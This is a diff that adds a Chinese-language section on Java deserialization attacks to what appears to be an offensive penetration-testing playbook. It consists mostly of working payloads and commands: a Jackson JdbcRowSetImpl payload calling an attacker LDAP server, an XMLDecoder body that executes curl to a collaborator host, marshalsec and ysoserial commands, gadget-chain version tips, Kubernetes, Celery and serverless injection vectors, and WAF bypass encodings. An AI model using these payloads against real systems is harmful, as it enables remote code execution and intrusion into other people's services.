@@ -146,6 +146,48 @@ curl -s -o /dev/null -m 40 -w 'sleep0 %{time_total}\n' '<TARGET>/' -H "Cookie: r
 java -jar ysoserial.jar CommonsBeanutils1 'nslookup $(hostname).<COLLAB>' > /tmp/ns.ser
 ```
 
+### 补充：offensive-deserialization 的可执行细节
+
+**本卡只覆盖原生流/Shiro/Fastjson/Weblogic/JNDI；同一张卡里还该认得这三个 sink**
+
+```java
+new XMLDecoder(inputStream).readObject();          // JDK 自带，XML 体直接进 ObjectInputStream 等价面
+new XStream().fromXML(userInput);                  // 未设 allowlist 即 RCE
+new ObjectMapper().enableDefaultTyping();          // Jackson 多态 typed（CVE-2017-7525 家族）
+@JsonTypeInfo(use = JsonTypeInfo.Id.CLASS)         // 基类上开了 CLASS 就等于开了口子
+```
+
+Jackson 形态的 payload（数组式 typed binding）：
+
+```json
+["com.sun.rowset.JdbcRowSetImpl",
+ {"dataSourceName":"ldap://<VPS>:1389/Exploit","autoCommit":true}]
+```
+
+XMLDecoder 形态（XML 当 body 发）：
+
+```xml
+<java class="java.beans.XMLDecoder">
+  <object class="java.lang.Runtime" method="getRuntime">
+    <void method="exec"><string>curl http://<COLLAB>/xd</string></void>
+  </object>
+</java>
+```
+
+**JMX/RMI 是独立一面**（1099/1098/9010/9011）：`nmap -sV -p 1099 --script rmi-dumpregistry <TARGET>` 先看注册表，再 `marshalsec.jndi.RMIRefServer "http://<VPS>:8080/#Exploit" 1099`；RMI 侧同样吃 `JRMPClient`。
+
+**gadget 与 JDK 版本的对应关系（选错链 = 白打）**：CC1 → commons-collections 3.1 且 **JDK < 8u72**；CC5/CC6 → 更高 JDK；**CC7 → Hashtable 入口，能绕一部分 `ObjectInputFilter`**；Spring1/2 → spring-core+beans；Hibernate1/2 → hibernate-core；CommonsBeanutils1 → commons-beanutils（Shiro 主力）；Groovy1、C3P0、JRMPClient（配 JRMPListener）。判依赖版本再选链，别按记忆里的顺序试。
+
+**现代向量（不止 HTTP 参数）**
+
+- **K8s admission webhook**：把 `rO0AB…` 序列化体塞进 Pod 的 annotation（`config-data: "rO0ABXNy…"`），等服务端反序列化——集群里做反序列化的准入控制器是被忽略的一大片。
+- **消息队列消费者**：往 Redis list 塞 pickled 任务即可打 Celery（`content-type: application/x-python-serialize`）；同理 RabbitMQ/Kafka 的 body 也会被 worker 反序列化。
+- **Serverless 触发链**：S3 上传对象 → 函数里 `pickle.loads(body)`，只要你能写那个桶就等于 RCE。
+
+**WAF/过滤器绕过（Java 侧）**：双重 base64（`base64|base64`，字节模式全变）、gzip 后 base64、URL 编码、JSON 里 `$type` 用 `\uXXXX` 转义、多参数拼接后再反序列化；Content-Type 换成 `application/x-java-serialized-object` 直接丢二进制体。
+
+**跨语言的同名面**（细节归 `deserialization-other`）：PHP `phpggc`（Laravel/Symfony/Monolog/Guzzle 链、`-p phar -pp header.jpg` 做图片马）、`.NET` ViewState/`TypeNameHandling`、Python `pickle.__reduce__` + `yaml.load`（`!!python/object/apply:os.system`）、Node `_$$ND_FUNC$$_function(){…}()`、Ruby `Marshal.load`/`YAML.load`。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
